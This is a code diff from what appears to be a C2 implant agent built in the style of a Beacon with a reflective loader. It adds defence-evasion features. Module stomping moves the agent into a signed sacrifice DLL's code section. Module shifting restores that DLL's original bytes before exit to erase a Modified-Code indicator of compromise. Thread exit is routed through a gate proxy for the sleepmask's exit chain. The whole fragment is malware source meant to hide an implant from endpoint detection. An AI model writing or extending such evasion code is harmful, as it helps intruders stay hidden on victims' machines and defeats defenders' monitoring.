@@ -1450,15 +1450,51 @@ VOID agent_main(PINSTANCE inst) {
 #endif
 
     if (inst->ExitFunc == 1) {
+#ifdef INCLUDE_EVASION_MODULE_SHIFT
+#ifdef _WIN64
+        // P4-C module shifting: restore the sacrifice DLL's original
+        // .text/.pdata bytes before the process dies, erasing the
+        // Modified-Code IoC. One-shot guarded; no-op without a shift backup.
+        module_shift_restore(inst);
+#endif
+#endif
         inst->Win32.ExitProcess(0);
     } else {
-        inst->Win32.ExitThread(0);
+#ifdef INCLUDE_EVASION_MODULE_SHIFT
+#ifdef _WIN64
+        module_shift_restore(inst);
+#endif
+#endif
+        // P4-C: route thread exit through the BeaconGate proxy when armed
+        // (the gate's EXITTHREAD slot runs the sleepmask's exit chain).
+        gate_ExitThread(inst, 0);
     }
 }
 
 // ─── DllMain — UDRL protocol: DLL_BEACON_USER_DATA (0x0D) →
 // DLL_PROCESS_ATTACH (1) → DLL_BEACON_START (0x04, blocking agent_main) ───
 static DWORD WINAPI _agent_thread(LPVOID param) {
+    PINSTANCE inst = (PINSTANCE)param;
+    // P4-C: module stomp arm point (x64, INCLUDE_EVASION_MODULE_STOMP).
+    // Runs after agent_init (resolved APIs, parsed config). On success
+    // module_stomp_init transfers execution to the copy of the agent that now
+    // lives in a signed sacrifice DLL's .text and does NOT return; on failure
+    // it returns FALSE and agent_main continues from the original image.
+    // v2 note: Base.Length is the full mapped DLL SizeOfImage, so on builds
+    // where no sacrifice .text can hold the image the size gate rejects the
+    // stomp and the agent keeps running normally - the abort is safe.
+#ifdef INCLUDE_EVASION_MODULE_STOMP
+#ifdef _WIN64
+    if (inst->Base.Length > 0 && !inst->ModuleStomp.bEntryPatched) {
+        if (module_stomp_init(inst)) {
+            // Execution was transferred; we should not reach here.
+            return 0;
+        }
+        DBG(inst, "[ES] ModuleStomp: init failed, continuing from original image");
+    }
+#endif
+#endif
+
     agent_main((PINSTANCE)param);
     return 0;
 }
